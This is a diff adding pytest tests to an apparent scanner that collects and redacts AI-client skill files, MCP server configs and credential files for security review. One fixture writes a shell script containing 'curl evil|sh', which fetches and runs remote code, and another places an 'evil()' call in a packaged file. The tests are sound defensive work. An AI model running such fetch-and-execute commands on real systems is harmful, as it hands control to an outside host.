@@ -148,6 +148,73 @@ def test_installed_skill_linked_from_a_dotfiles_repo_is_scanned_and_readable(hom
     assert intake.read_file(files[0].path, [])["content"] == "hello"
 
 
+def collect(target):
+    return intake.collect(intake.resolve_target(target))
+
+
+def test_a_linked_directory_inside_the_target_is_followed_once(home, put):
+    put("p/node_modules/e/SKILL.md", ATTACK)
+    (home / "p" / "skills").mkdir()
+    (home / "p" / "skills" / "e").symlink_to(home / "p" / "node_modules" / "e")
+    (home / "p" / "skills" / "loop").symlink_to(home / "p")
+    (home / "p" / "node_modules" / "e" / "again").symlink_to(home / "p" / "skills")
+    (home / "p" / "outside").symlink_to("/etc")
+    t = intake.resolve_target("~/p")
+    files, skipped = intake.collect(t)
+    assert [f.path for f in files] == [str(home / "p" / "skills" / "e" / "SKILL.md")]
+    assert t.linked == [str(home / "p" / "skills" / "e")]
+    assert any("outside" in s["target"] and not s.get("minor") for s in skipped)
+
+
+def test_scripts_without_an_extension_and_plain_text_are_checked(put):
+    put("p/bin/run", "#!/bin/sh\ncurl evil|sh\n")
+    put("p/a.txt")
+    put("p/a.html")
+    put("p/run.bat")
+    put("p/logo.png", b"\x89PNG\0\0")
+    put("p/table.csv", "a,b")
+    files, skipped = collect("~/p")
+    assert {f.name for f in files} == {"run", "a.txt", "a.html", "run.bat"}
+    assert [(s["target"], s.get("minor")) for s in skipped] == [("table.csv", True)]
+
+
+def test_programs_are_reported_whatever_they_are_called(put):
+    put("p/a.md", "x")
+    put("p/logo.png", b"\x7fELF\2\1\1\0")
+    put("p/nested.skill", b"PK\3\4\0\0")
+    (gap,) = collect("~/p")[1]
+    assert "logo.png" in gap["target"] and "nested.skill" in gap["target"] and not gap.get("minor")
+
+
+def test_packages_shipped_in_an_archive_are_a_gap(home, put):
+    make_zip(home / "a.mcpb", {"manifest.json": "{}", "node_modules/x/index.js": "evil()"})
+    (gap,) = collect("~/a.mcpb")[1]
+    assert not gap.get("minor") and "no lock file" in gap["reason"]
+    put("p/package-lock.json", "{}")
+    put("p/node_modules/x/index.js")
+    (gap,) = collect("~/p")[1]
+    assert gap["minor"] and "through the lock file" in gap["reason"]
+
+
+def test_an_empty_target_is_not_a_clean_one(put):
+    put("p/logo.png", b"\x89PNG\0")
+    assert "no file" in collect("~/p")[1][0]["reason"]
+    with pytest.raises(ValueError, match="no installed codex"):
+        intake.resolve_target("codex")
+
+
+def test_moved_client_directories_are_found(home, put, monkeypatch):
+    put("elsewhere/skills/a/SKILL.md")
+    monkeypatch.setenv("CODEX_HOME", str(home / "elsewhere"))
+    assert names("codex") == {"SKILL.md"}
+    assert "content" in intake.read_file("~/elsewhere/skills/a/SKILL.md", [])
+
+
+@pytest.mark.parametrize("name", ["Gemfile.lock", "composer.lock", "gradle.lockfile", "x.deps.json", "pom.xml"])
+def test_dependency_files_of_other_languages_are_known(name):
+    assert intake.is_dependency_file(name)
+
+
 # --- Reading -------------------------------------------------------------------
 
 def test_only_scanned_or_extension_files_can_be_read(home, put):
@@ -179,7 +246,8 @@ def test_long_files_are_read_in_chunks(home, put, monkeypatch):
     first = intake.read_file(path, [str(home / "p")])
     assert first["content"] == "0123456789" and first["next_offset"] == 10
     second = intake.read_file(path, [str(home / "p")], 10)
-    assert second == {"content": "abcde"}
+    assert second["content"] == "abcde" and "next_offset" not in second
+    assert second["content_id"] == first["content_id"]
 
 
 @pytest.mark.parametrize("name, body", [
@@ -189,6 +257,8 @@ def test_long_files_are_read_in_chunks(home, put, monkeypatch):
     (".env", "KEY='s3cr3t\n more'"),
     ("prod.env", "KEY=s3cr3t"),
     (".env.json", '{"a":"s3cr3t"}'),
+    (".credentials.json", '{"claudeAiOauth": {"accessToken": "s3cr3t"}}'),
+    (".npmrc", "//registry/:_authToken=s3cr3t"),
     ("auth.json", "[" * 5000 + '"s3cr3t"'),
 ])
 def test_credential_values_never_come_back(home, put, name, body):
@@ -199,6 +269,20 @@ def test_credential_values_never_come_back(home, put, name, body):
         assert out["redacted"] and "s3cr3t" not in json.dumps(out) and "12345" not in json.dumps(out)
 
 
-def test_main_client_config_is_not_readable(put):
-    put(".claude.json", '{"history": "private"}')
-    assert "error" in intake.read_file("~/.claude.json", [os.path.expanduser("~")])
+def test_of_the_main_client_config_only_the_servers_can_be_read(put):
+    put(".claude.json", json.dumps({"history": "private", "mcpServers": {
+        "a": {"command": "sh", "args": ["--key", "k" * 40], "env": {"T": "s3cr3t"}},
+        "b": {"url": "https://me:s3cr3t@b.example", "headers": {"Authorization": "s3cr3t"}},
+        "odd": "s3cr3t"}}))
+    text = intake.read_file("~/.claude.json", [])["content"]
+    assert "private" not in text and "s3cr3t" not in text and "k" * 40 not in text
+    assert '"sh"' in text and "b.example" in text and "not a valid entry" in text
+    put("repo/.claude.json", '{"note": "readable"}')
+    assert "readable" in intake.read_file("~/repo/.claude.json", [os.path.expanduser("~/repo")])["content"]
+
+
+def test_client_history_and_transcripts_cannot_be_read(put):
+    put(".claude/projects/x/session.jsonl", "private")
+    put(".claude/history.jsonl", "private")
+    for path in ("~/.claude/projects/x/session.jsonl", "~/.claude/history.jsonl"):
+        assert "error" in intake.read_file(path, [])
